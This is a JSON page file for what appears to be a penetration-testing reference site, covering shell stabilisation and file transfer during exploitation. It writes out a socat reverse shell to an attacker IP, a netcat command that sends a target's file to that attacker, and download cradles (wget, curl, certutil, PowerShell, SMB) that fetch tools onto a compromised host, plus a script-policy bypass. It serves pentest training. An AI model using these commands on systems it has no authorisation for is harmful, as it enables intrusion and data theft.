@@ -1,0 +1,810 @@
+{
+ "id": "4011e51238b581f6ac9af76979de40a7",
+ "slug": "shells",
+ "title": "Shells & File Transfer — Complete Command Reference",
+ "navTitle": "",
+ "icon": "🐚",
+ "sector": "exploitation",
+ "group": "exploitation",
+ "groupLabel": "Exploitation & Payloads",
+ "kind": "workflow",
+ "order": 20,
+ "reviewed": "2026-12-05",
+ "tags": [
+  "shells",
+  "transfer"
+ ],
+ "description": "get a usable interactive shell, then move files in both directions without guessing which cradle the target supports. One page: serve → download → upload → verify.",
+ "intro": [],
+ "sections": [
+  {
+   "id": "shells-pick-the-channel-first",
+   "title": "Pick the channel first",
+   "rawTitle": "Pick the channel first",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Need",
+      "Tool",
+      "Runs on"
+     ],
+     "rows": [
+      [
+       "Stable TTY from a dumb shell",
+       "`python3 pty.spawn`, `socat`",
+       "target"
+      ],
+      [
+       "Serve a file over HTTP",
+       "`python3 -m http.server`",
+       "Kali"
+      ],
+      [
+       "Serve a file over SMB",
+       "`impacket-smbserver`",
+       "Kali"
+      ],
+      [
+       "Download on Linux",
+       "`wget`, `curl`",
+       "target"
+      ],
+      [
+       "Download on Windows",
+       "`certutil`, `IWR`, `copy`",
+       "target"
+      ],
+      [
+       "Upload to Linux",
+       "`scp`",
+       "target"
+      ],
+      [
+       "Upload to Windows",
+       "`nxc --put-file`, SMB share write",
+       "Kali / target"
+      ],
+      [
+       "Pull a file back",
+       "`nxc --get-file`, SMB share, base64",
+       "Kali"
+      ]
+     ]
+    },
+    {
+     "type": "p",
+     "text": "**Rule:** prefer HTTP for downloads, SMB for bulk or when HTTP is filtered, and base64 only for small text (keys, scripts). Never assume `certutil` exists just because the host is Windows."
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "shells-stabilise-the-shell",
+   "title": "Stabilise the shell",
+   "rawTitle": "A. Stabilise the shell",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "shells-01",
+     "n": "01",
+     "title": "Get a real TTY",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "target",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "python3 -c 'import pty;pty.spawn(\"/bin/bash\")'\n# or, if python is absent\nscript -qc /bin/bash /dev/null"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a prompt where arrow keys and `Ctrl-C` behave normally.",
+      "decision": "python3 exists → this is the fastest route. No python → `script`, then `socat` (Step 03).",
+      "next": "Step 02.",
+      "mistake": "stopping at `pty.spawn` and not fixing the terminal — you get a TTY that still has no job control or echo.",
+      "evidence": "the command used and the resulting prompt."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "shells",
+     "tags": [
+      "shells",
+      "transfer"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "shells-02",
+     "n": "02",
+     "title": "Fix terminal settings",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "either",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "# in the target shell\nexport TERM=xterm\nstty rows 40 cols 160\n# in Kali: background the shell, then\nstty raw -echo; fg"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`sudo`, `vim`, `nano` and `su` accepting input correctly; `Ctrl-C` not killing the shell.",
+      "decision": "still broken → Step 03 (socat gives a fully functional PTY).",
+      "next": "proceed with enumeration, or Step 03 if tools need a TTY.",
+      "mistake": "running `stty raw -echo` on the **target**. It belongs on **Kali** after you background the shell, then `fg`.",
+      "evidence": "the `stty -a` output on the target."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "shells",
+     "tags": [
+      "shells",
+      "transfer"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "shells-03",
+     "n": "03",
+     "title": "socat full TTY (when python is missing)",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "either",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "# Kali listener\nsocat file:`tty`,raw,echo=0 tcp-listen:<LOCAL_PORT>,reuseaddr\n# target\nsocat exec:'bash -li',pty,stderr,setsid,sigint,sane tcp:<ATTACKER_IP>:<LOCAL_PORT>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a prompt with working job control and history.",
+      "decision": "`socat` is not on the target → upload a static binary (Step 04/05) or stay with `script`.",
+      "next": "enumerate.",
+      "mistake": "forgetting `sane` on the target side — the terminal stays in raw mode after exit.",
+      "evidence": "the working prompt."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "shells",
+     "tags": [
+      "shells",
+      "transfer"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "shells-serve-files-from-kali",
+   "title": "Serve files from Kali",
+   "rawTitle": "B. Serve files from Kali",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "shells-04",
+     "n": "04",
+     "title": "HTTP server",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "python3 -m http.server <LOCAL_PORT>\npython3 -m http.server <LOCAL_PORT> --directory <OUTPUT_DIR>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`Serving HTTP on 0.0.0.0 port …` and a `GET` line per download.",
+      "decision": "the target can reach you → this is the default channel. Target cannot reach Kali → see the pivoting note.",
+      "next": "Step 07 (Linux) or Step 10/11 (Windows).",
+      "mistake": "starting the server in the wrong directory. Use `--directory` or `cd` first — the target sees only the current folder.",
+      "evidence": "the access log line for the transferred file."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "shells",
+     "tags": [
+      "shells",
+      "transfer"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "shells-05",
+     "n": "05",
+     "title": "SMB server",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "impacket-smbserver share $(pwd) -smb2support -username <USERNAME> -password <PASSWORD>\n# Windows target\ncopy \\\\<ATTACKER_IP>\\share\\<FILE> C:\\Windows\\Temp\\<FILE>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`Config file` / `Serving` lines and the file appearing on the target.",
+      "decision": "HTTP is blocked but 445 outbound works → SMB. Modern Windows refuses guest SMB → always set `-username`/`-password`.",
+      "next": "execute or verify (Step 15).",
+      "mistake": "running smbserver without credentials on a hardened host — Windows blocks insecure guest auth by default.",
+      "evidence": "the SMB log and the transferred file."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "shells",
+     "tags": [
+      "shells",
+      "transfer"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "shells-06",
+     "n": "06",
+     "title": "Netcat: banner grab and ad-hoc transfer",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "# banner grab\nnc -nv <TARGET_IP> <TARGET_PORT>\n# receive a file (Kali)\nnc -lvnp <LOCAL_PORT> > <OUTPUT_FILE>\n# send a file (target)\nnc <ATTACKER_IP> <LOCAL_PORT> < <FILE>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "the service banner, or a completed file with matching size.",
+      "decision": "no banner → the port may be filtered or TLS-wrapped; use `openssl s_client`.",
+      "next": "verify integrity (Step 15).",
+      "mistake": "omitting `-l` and accidentally connecting out instead of listening, or omitting `-n` so netcat stalls on DNS. `nc -lvnp <LOCAL_PORT>` works on this build (verified); `nc -l -p <LOCAL_PORT>` is the equivalent long form.",
+      "evidence": "the banner text or the received file hash."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "shells",
+     "tags": [
+      "shells",
+      "transfer"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "shells-linux-target",
+   "title": "Linux target",
+   "rawTitle": "C. Linux target",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "shells-07",
+     "n": "07",
+     "title": "wget",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "either",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "wget http://<ATTACKER_IP>:<LOCAL_PORT>/<FILE> -O /tmp/<FILE>\n# optional: headers only, or mirror a site\nwget --server-response http://<ATTACKER_IP>:<LOCAL_PORT>/<FILE>\nwget --mirror http://<TARGET_IP>/"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`'<FILE>' saved` and the expected byte count.",
+      "decision": "wget missing → Step 08 (curl) or `python3 -c` with urllib.",
+      "next": "`chmod +x` and run, or Step 15.",
+      "mistake": "forgetting `-O /tmp/<FILE>` — the file lands in the current directory with a name derived from the URL.",
+      "evidence": "the saved path and `ls -l`."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "shells",
+     "tags": [
+      "shells",
+      "transfer"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "shells-08",
+     "n": "08",
+     "title": "curl",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "either",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -o /tmp/<FILE> http://<ATTACKER_IP>:<LOCAL_PORT>/<FILE>\ncurl -s -O http://<ATTACKER_IP>:<LOCAL_PORT>/<FILE>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "the file on disk, no HTML error page.",
+      "decision": "curl missing → `wget`, or `busybox wget` on embedded systems.",
+      "next": "execute or verify.",
+      "mistake": "downloading an error page because the URL is wrong — always check the size and `file` type before running it.",
+      "evidence": "`ls -l` and `file /tmp/<FILE>`."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "shells",
+     "tags": [
+      "shells",
+      "transfer"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "shells-09",
+     "n": "09",
+     "title": "scp (both directions)",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "either",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "# upload from Kali\nscp <FILE> <USERNAME>@<TARGET_IP>:/tmp/<FILE>\n# download to Kali\nscp <USERNAME>@<TARGET_IP>:/tmp/<FILE> <OUTPUT_DIR>/\n# non-standard port\nscp -P <TARGET_PORT> <FILE> <USERNAME>@<TARGET_IP>:/tmp/<FILE>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a progress bar and the file at the destination.",
+      "decision": "SSH is open and you have a password or key → fastest bidirectional channel.",
+      "next": "verify (Step 15).",
+      "mistake": "using `-p` for the port. In scp the port flag is capital `-P`; lowercase preserves timestamps.",
+      "evidence": "the scp output and destination listing."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "shells",
+     "tags": [
+      "shells",
+      "transfer"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "shells-windows-target",
+   "title": "Windows target",
+   "rawTitle": "D. Windows target",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "shells-10",
+     "n": "10",
+     "title": "certutil",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "windows",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "cmd",
+       "code": "certutil -urlcache -split -f http://<ATTACKER_IP>:<LOCAL_PORT>/<FILE> C:\\Windows\\Temp\\<FILE>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`CertUtil: -URLCache command completed successfully` and the file in `Temp`.",
+      "decision": "certutil is blocked by AV/AppLocker → Step 11 or Step 12.",
+      "next": "run it, or Step 15.",
+      "mistake": "omitting `-split -f` — without them certutil may cache instead of writing the file where you expect.",
+      "evidence": "the certutil output and `dir C:\\Windows\\Temp`."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "shells",
+     "tags": [
+      "shells",
+      "transfer"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "shells-11",
+     "n": "11",
+     "title": "PowerShell download",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "windows",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "powershell",
+       "code": "IWR -Uri http://<ATTACKER_IP>:<LOCAL_PORT>/<FILE> -OutFile C:\\Windows\\Temp\\<FILE>\nInvoke-WebRequest -Uri http://<ATTACKER_IP>:<LOCAL_PORT>/<FILE> -OutFile C:\\Windows\\Temp\\<FILE>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "no error and the file present.",
+      "decision": "`IWR` blocked by script policy → `powershell -ep bypass -c \"IWR …\"` or Step 12.",
+      "next": "execute, or Step 15.",
+      "mistake": "using `-OutFile` with a relative path from a shell whose working directory you do not control. Always use the full `C:\\…` path.",
+      "evidence": "`Get-Item` on the downloaded file."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "shells",
+     "tags": [
+      "shells",
+      "transfer"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "shells-12",
+     "n": "12",
+     "title": "Copy from an SMB share",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "windows",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "cmd",
+       "code": "copy \\\\<ATTACKER_IP>\\share\\<FILE> C:\\Windows\\Temp\\<FILE>"
+      },
+      {
+       "lang": "bash",
+       "code": "# or pull a specific file back to Kali\nnxc smb <TARGET_IP> -u <USERNAME> -p <PASSWORD> --get-file \\Windows\\Temp\\<FILE> ./<FILE>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`1 file(s) copied` / the file appearing locally.",
+      "decision": "outbound 445 works → this is the most reliable Windows channel. No SMB → HTTP cradles.",
+      "next": "verify (Step 15).",
+      "mistake": "forgetting the double backslash prefix for a UNC path (`\\<ATTACKER_IP>\\share`), which turns it into a local path.",
+      "evidence": "the copy output and the file hash."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "shells",
+     "tags": [
+      "shells",
+      "transfer"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "shells-13",
+     "n": "13",
+     "title": "Push with NetExec",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "nxc smb <TARGET_IP> -u <USERNAME> -p <PASSWORD> --put-file <FILE> \\Windows\\Temp\\<FILE>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`File <FILE> was uploaded` or no error, and the file on the target.",
+      "decision": "you have SMB admin → push without touching the target's download tools. No admin → use an HTTP/WMI method.",
+      "next": "execute via `-x`, or verify.",
+      "mistake": "passing a full `C:\\…` path where nxc expects a share-relative path (`\\Windows\\Temp<FILE>`). Check the version's help.",
+      "evidence": "the nxc output and `dir` on the target."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "shells",
+     "tags": [
+      "shells",
+      "transfer"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "shells-14",
+     "n": "14",
+     "title": "Base64 (text and small binaries)",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "either",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "# encode (Linux)\nbase64 -w0 <FILE> > <OUTPUT_FILE>\n# decode (Linux target)\nbase64 -d <OUTPUT_FILE> > <FILE>"
+      },
+      {
+       "lang": "powershell",
+       "code": "# decode (Windows PowerShell)\n[IO.File]::WriteAllBytes(\"C:\\Windows\\Temp\\<FILE>\",[Convert]::FromBase64String(\"<BASE64_BLOB>\"))"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "the decoded file's hash matching the source.",
+      "decision": "no network egress and only a text channel (RDP clipboard, web shell) → base64. Large binaries → split into chunks and reassemble.",
+      "next": "verify (Step 15).",
+      "mistake": "pasting a wrapped base64 blob. Use `-w0` to disable line wrapping, or the Windows decode fails silently.",
+      "evidence": "matching hashes on both ends."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "shells",
+     "tags": [
+      "shells",
+      "transfer"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "shells-verify-integrity",
+   "title": "Verify integrity",
+   "rawTitle": "E. Verify integrity",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "shells-15",
+     "n": "15",
+     "title": "Confirm the transfer",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "either",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "md5sum <FILE>\nsha256sum <FILE>"
+      },
+      {
+       "lang": "cmd",
+       "code": "# Windows cmd\ncertutil -hashfile C:\\Windows\\Temp\\<FILE> SHA256"
+      },
+      {
+       "lang": "powershell",
+       "code": "# Windows PowerShell — Get-FileHash is a cmdlet, not a cmd.exe built-in\nGet-FileHash C:\\Windows\\Temp\\<FILE> -Algorithm SHA256"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "identical hashes on Kali and the target.",
+      "decision": "mismatch → the transfer truncated (text mode, base64 wrapping, or an error page). Re-send with a binary-safe method.",
+      "next": "execute the file, or attach the hash to your notes.",
+      "mistake": "comparing hashes of a file that was modified by the target (line-ending conversion). Hash the exact artifact you will use.",
+      "evidence": "both hash outputs side by side."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "shells",
+     "tags": [
+      "shells",
+      "transfer"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "shells-decision-tree",
+   "title": "Decision tree",
+   "rawTitle": "F. Decision tree",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Situation",
+      "Do this",
+      "Do **not**"
+     ],
+     "rows": [
+      [
+       "Dumb shell, python present",
+       "`pty.spawn` • `stty` (Steps 01-02)",
+       "Work in a shell without job control"
+      ],
+      [
+       "Linux target, HTTP outbound",
+       "`wget`/`curl` (Steps 07-08)",
+       "Try certutil on Linux"
+      ],
+      [
+       "Windows target, HTTP outbound",
+       "certutil or IWR (Steps 10-11)",
+       "Assume PowerShell is unrestricted"
+      ],
+      [
+       "HTTP filtered, SMB open",
+       "smbserver + `copy` (Steps 05/12)",
+       "Use guest SMB on modern Windows"
+      ],
+      [
+       "Have SMB admin",
+       "`nxc --put-file` (Step 13)",
+       "Upload by hand"
+      ],
+      [
+       "Only a text channel",
+       "base64 (Step 14)",
+       "Paste a wrapped blob"
+      ],
+      [
+       "Need a file **back**",
+       "`nxc --get-file`, SMB, or base64",
+       "Screenshot the content"
+      ],
+      [
+       "Transfer \"worked\" but file won't run",
+       "Wrong architecture / truncation",
+       "Re-run it blindly"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "shells-troubleshooting",
+   "title": "Troubleshooting",
+   "rawTitle": "G. Troubleshooting",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Symptom",
+      "Cause",
+      "Fix"
+     ],
+     "rows": [
+      [
+       "Downloaded file is HTML",
+       "Wrong URL / 404 page",
+       "Check the server log and `file` output"
+      ],
+      [
+       "`Permission denied` executing",
+       "No `+x` bit",
+       "`chmod +x <FILE>`"
+      ],
+      [
+       "`Text file busy`",
+       "File running or mounted noexec",
+       "Copy to `/tmp` and `chmod`"
+      ],
+      [
+       "certutil writes nothing",
+       "Cached / wrong flags",
+       "`-urlcache -split -f`"
+      ],
+      [
+       "SMB `access denied`",
+       "Guest blocked",
+       "Add `-username`/`-password`"
+      ],
+      [
+       "scp `connection refused`",
+       "SSH not open",
+       "Use HTTP/SMB, or another port"
+      ],
+      [
+       "base64 decode fails",
+       "Line wrapping / bad padding",
+       "`-w0`, verify length multiple of 4"
+      ],
+      [
+       "Transfer stalls on large file",
+       "Timeout / MTU",
+       "Split with `split`, or use SMB"
+      ]
+     ]
+    },
+    {
+     "type": "p",
+     "text": "**Pivoting variant.** If the target can only reach the **pivot**, do not serve from Kali. Either upload the tool to the pivot and serve it there, or reverse-forward Kali's server onto the pivot:"
+    },
+    {
+     "type": "code",
+     "lang": "bash",
+     "code": "# on Kali — expose local 8000 on the pivot's 8000\nssh -R 8000:127.0.0.1:8000 <USERNAME>@<PIVOT_IP>\n# on the target — download through the pivot\nwget http://<PIVOT_IP>:8000/<FILE> -O /tmp/<FILE>"
+    },
+    {
+     "type": "p",
+     "text": "`scp` through a proxy needs a ProxyCommand; simpler to use `nxc --put-file`/`--get-file` or SMB, which ride the existing tunnel without extra configuration."
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "shells-evidence-to-preserve",
+   "title": "Evidence to preserve",
+   "rawTitle": "H. Evidence to preserve",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "The cradle command and the server-side log line proving the transfer.",
+      "The file hash on both ends.",
+      "For shells: the stabilisation sequence that made the TTY usable.",
+      "Where the file was written on the target (full path)."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "shells-references",
+   "title": "References",
+   "rawTitle": "J. References",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "HackTricks file transfer: [https://book.hacktricks.wiki/en/generic-hacking/exfiltration-os-command.html](https://book.hacktricks.wiki/en/generic-hacking/exfiltration-os-command.html)",
+      "Impacket smbserver: [https://github.com/fortra/impacket](https://github.com/fortra/impacket)",
+      "NetExec wiki: [https://www.netexec.wiki/](https://www.netexec.wiki/)"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "shells-verification-note",
+   "title": "Verification note",
+   "rawTitle": "K. Verification note",
+   "blocks": [
+    {
+     "type": "p",
+     "text": "`wget`, `curl`, `scp`, `python3 -m http.server`, `impacket-smbserver`, `nxc`, `nc`, `socat`, `base64` and `md5sum` are installed here and their flags were checked against local help, so those steps are **Syntax Checked**. Windows built-ins (`certutil`, `IWR`, `copy`) are documented syntax, also **Syntax Checked**; the `socat` TTY sequence was not executed against a live target and is **Documented**. Nothing was executed against a live target for this page, so no step is **Lab Tested**."
+    }
+   ],
+   "tables": []
+  }
+ ],
+ "stepCount": 15,
+ "commandCount": 19
+}
